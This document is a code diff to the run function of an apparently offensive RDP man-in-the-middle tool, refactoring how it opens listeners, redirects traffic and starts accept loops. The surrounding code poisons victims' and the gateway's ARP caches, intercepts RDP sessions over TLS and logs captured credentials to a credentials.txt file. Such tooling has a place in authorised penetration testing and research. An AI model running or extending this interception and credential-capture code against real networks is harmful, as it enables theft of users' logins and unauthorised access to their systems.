@@ -35,8 +35,8 @@ import threading
 from .. import certreq
 from ..certs import CertStore, upstream_context
 from ..logging_utils import cred, log
-from ..net import (ARPSpoofer, NetRedirect, Shutdown, exclude_targets, expand_targets,
-                   is_ipv6, listen_socket, original_dst)
+from ..net import (ARPSpoofer, Shutdown, enable_redirects, exclude_targets, expand_targets,
+                   is_ipv6, open_listeners, original_dst, start_accept_loops)
 
 # RDP negotiation (MS-RDPBCGR) - protocol bitmask
 PROTOCOL_SSL = 1
@@ -521,24 +521,12 @@ def run(args):
                  "(machine=%s dc=%s domain=%s)",
                  args.machine_account, args.dc_ip, args.domain)
 
-    srv = listen_socket(args.listen_addr, port)
-    log.info("[TLS] RDP MITM listening on [%s]:%d", args.listen_addr, port)
+    socks = open_listeners(args, port, "TLS RDP MITM")
 
-    redirect = NetRedirect([port], port, only_ips=servers, ipv6=is_ipv6(args.listen_addr))
     shutdown = Shutdown()
     spoofer = None
-
-    def accept_loop():
-        while not shutdown.stopping():
-            try:
-                RdpConn(srv.accept()[0]).start()
-            except OSError:
-                break
-
-    redirect.enable()
-    shutdown.register(lambda: srv.close())
-    shutdown.register(redirect.disable)
-    if not args.no_arp:
+    enable_redirects(args, shutdown, [port], port, servers)
+    if not (args.no_arp or args.observe_only):
         # poison the victims AGAINST the RDP servers (direct intra-subnet traffic)
         # AND the gateway (servers outside the subnet).
         spoofer = ARPSpoofer(victims, args.gateway, args.interface,
@@ -546,7 +534,7 @@ def run(args):
         spoofer.start()
         shutdown.register(spoofer.stop)
 
-    threading.Thread(target=accept_loop, daemon=True).start()
+    start_accept_loops(socks, shutdown, RdpConn)
     log.info("[*] Waiting for RDP connections... (Ctrl-C to stop)")
     log.info("[*] Credentials -> %s/credentials.txt", args.logdir)
     shutdown.serve_forever()
